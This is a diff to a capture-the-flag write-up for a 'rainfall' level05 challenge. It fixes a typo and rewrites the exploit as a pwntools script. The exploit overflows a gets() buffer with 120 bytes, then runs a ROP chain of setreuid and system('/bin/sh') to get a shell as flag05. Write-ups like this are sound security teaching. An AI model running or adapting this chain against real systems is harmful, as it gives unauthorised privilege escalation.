@@ -32,7 +32,7 @@ static void run_query(void)
     gets(query);
 ```
 
-So it all loooks like level03 situation, so we tried to do the same ROP chain. We juste need to change the offset to 120 bytes, and the uid to flag05 :
+So it all looks like level03 situation, so we tried to do the same ROP chain. We juste need to change the offset to 120 bytes, and the uid to flag05 :
 
 ## Solving
 
@@ -43,10 +43,8 @@ flag05:x:1022:1024::/home/flag05:/usr/sbin/nologin
           UID
 ```
 
-```shell
-level05@rainfall:~$ python3 -c '
-import sys, struct
-p64 = lambda x: struct.pack("<Q", x)
+```python
+from pwn import *
 
 payload  = b"A" * 120
 payload += p64(0x7ffff7d0c08d)   # pop rdi ; ret
@@ -57,7 +55,7 @@ payload += p64(0x7ffff7d27370)   # setreuid
 payload += p64(0x7ffff7d0c08d)   # pop rdi ; ret
 payload += p64(0x7ffff7dcc42f)   # "/bin/sh"
 payload += p64(0x7ffff7c58750)   # system
-sys.stdout.buffer.write(payload)' > /tmp/test
+sys.stdout.buffer.write(payload)
 ```
 
 ````shell
